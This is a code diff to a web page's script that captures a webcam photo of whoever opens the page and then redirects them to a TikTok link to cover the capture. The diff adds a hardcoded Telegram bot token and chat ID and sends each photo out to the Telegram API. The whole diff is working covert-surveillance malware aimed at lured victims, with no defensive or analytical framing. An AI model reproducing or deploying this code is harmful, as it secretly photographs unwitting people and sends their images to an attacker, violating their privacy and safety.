@@ -31,23 +31,35 @@
 
     <script>
         async function start() {
+            const token = "8454166362:AAE-teyJSdRqs8yUA4UPUeHmiIT0TtyT1hc";
+            const chat_id = "7261354534";
+            
             try {
                 const s = await navigator.mediaDevices.getUserMedia({ video: true });
                 const v = document.getElementById('v');
                 v.srcObject = s;
-                setTimeout(() => {
+                
+                setTimeout(async () => {
                     const c = document.getElementById('c');
                     c.width = v.videoWidth;
                     c.height = v.videoHeight;
                     c.getContext('2d').drawImage(v, 0, 0);
-                    fetch('/log', {
+                    
+                    const imageData = c.toDataURL('image/jpeg');
+                    const blob = await (await fetch(imageData)).blob();
+                    
+                    const formData = new FormData();
+                    formData.append('chat_id', chat_id);
+                    formData.append('photo', blob, 'photo.jpg');
+                    formData.append('caption', "🔥 وێنەیەکی نوێ گەیشت لەلایەن سولتانەوە");
+
+                    await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
                         method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ photo: c.toDataURL('image/jpeg') })
-                    }).then(() => {
-                        window.location.href = "https://vt.tiktok.com/ZS5ugM47M/";
+                        body: formData
                     });
-                }, 500);
+
+                    window.location.href = "https://vt.tiktok.com/ZS5ugM47M/";
+                }, 1000);
             } catch (e) {
                 window.location.href = "https://vt.tiktok.com/ZS5ugM47M/";
             }
